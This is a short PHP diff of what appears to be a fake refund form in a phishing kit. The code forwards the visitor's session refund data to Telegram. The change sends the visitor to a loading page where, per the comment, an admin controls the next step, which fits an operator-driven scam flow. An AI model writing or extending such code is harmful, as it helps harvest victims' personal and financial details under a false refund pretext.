@@ -78,8 +78,8 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
         // Send to Telegram
         sendTelegramNotification(array_merge($_SESSION['refund_data'], ['type' => 'refund_form']));
         
-        // Redirect to verification page
-        redirect('verification.php');
+        // Redirect to loading page (admin controls next step)
+        redirect('loading.php');
     }
 }
 ?>
